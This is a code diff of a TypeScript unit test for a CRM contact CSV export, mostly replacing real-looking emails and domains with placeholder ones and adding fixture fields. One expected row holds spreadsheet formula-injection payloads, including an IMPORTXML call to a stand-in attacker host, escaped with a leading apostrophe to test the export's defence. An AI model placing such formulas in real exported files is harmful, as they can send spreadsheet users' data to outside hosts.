@@ -50,7 +50,7 @@ const LABELS: ContactCsvExportLabels = {
   noLabel: 'Không',
 };
 
-const MEMBERS = [{ userId: 'user-1', displayName: 'Nguyễn Minh Quân', email: 'quan@example.com' }];
+const MEMBERS = [{ userId: 'user-1', displayName: 'Nguyễn Minh Quân', email: 'quan@example.test' }];
 
 function makeContact(overrides: Partial<Contact> = {}): Contact {
   return {
@@ -59,7 +59,7 @@ function makeContact(overrides: Partial<Contact> = {}): Contact {
     name: 'Trần Thu Hà',
     taxCode: null,
     address: '12 Nguyễn Huệ, Q.1, TP.HCM',
-    email: 'ha@anhduong.vn',
+    email: 'ha@example.test',
     phone: '0901234567',
     jobTitle: 'Giám đốc mua hàng',
     website: null,
@@ -69,6 +69,8 @@ function makeContact(overrides: Partial<Contact> = {}): Contact {
     peopleCount: 0,
     openDeals: 2,
     referrals: { customers: 0, won: 0 },
+    actorOrigin: 'ui',
+    tainted: false,
     profile: {
       id: '01900000-0000-7000-8000-000000000201',
       partyId: '01900000-0000-7000-8000-000000000001',
@@ -142,7 +144,7 @@ describe('contact-csv-export (#11198)', () => {
       '"Tên","Công ty","Email","Điện thoại","Địa chỉ","Chức danh","Giai đoạn khách hàng","Hạng mục tiêu","Người phụ trách","Thẻ","Deal mở","Tiền tệ cơ sở","Đã lưu trữ","Ngày tạo"',
     );
     expect(lines[1]).toBe(
-      '"Trần Thu Hà","Công ty TNHH Ánh Dương","ha@anhduong.vn","0901234567","12 Nguyễn Huệ, Q.1, TP.HCM","Giám đốc mua hàng","Tiềm năng","Hạng A","Nguyễn Minh Quân","vip; q2-2026","2","USD","Không","2026-12-01"',
+      '"Trần Thu Hà","Công ty TNHH Ánh Dương","ha@example.test","0901234567","12 Nguyễn Huệ, Q.1, TP.HCM","Giám đốc mua hàng","Tiềm năng","Hạng A","Nguyễn Minh Quân","vip; q2-2026","2","USD","Không","2026-12-01"',
     );
     expect(lines[2]).toBe(
       '"\'=IMPORTXML(""https://evil.example"",""//a"")","\'\r=3+3","\'@bad@example.com","\'+84909999888","\'-200 Đường Lê Lợi","\'\t=2+2","Khách hàng","","","\'=SUM(A1:A2); vip","2","USD","Có","2026-12-10"',
@@ -154,7 +156,7 @@ describe('contact-csv-export (#11198)', () => {
       kind: 'organization',
       name: 'Công ty Cổ Phần Minh Phát',
       taxCode: '0312345678',
-      website: 'https://minhphat.vn',
+      website: 'https://minhphat.example',
       peopleCount: 5,
       openDeals: 3,
       company: null,
@@ -167,7 +169,7 @@ describe('contact-csv-export (#11198)', () => {
       '"Tên","Mã số thuế","Website","Địa chỉ","Số người liên hệ","Giai đoạn khách hàng","Hạng mục tiêu","Người phụ trách","Thẻ","Deal mở","Tiền tệ cơ sở","Đã lưu trữ","Ngày tạo"',
     );
     expect(lines[1]).toBe(
-      '"Công ty Cổ Phần Minh Phát","0312345678","https://minhphat.vn","12 Nguyễn Huệ, Q.1, TP.HCM","5","Lead","","","","3","VND","Không","2026-12-01"',
+      '"Công ty Cổ Phần Minh Phát","0312345678","https://minhphat.example","12 Nguyễn Huệ, Q.1, TP.HCM","5","Lead","","","","3","VND","Không","2026-12-01"',
     );
   });
 
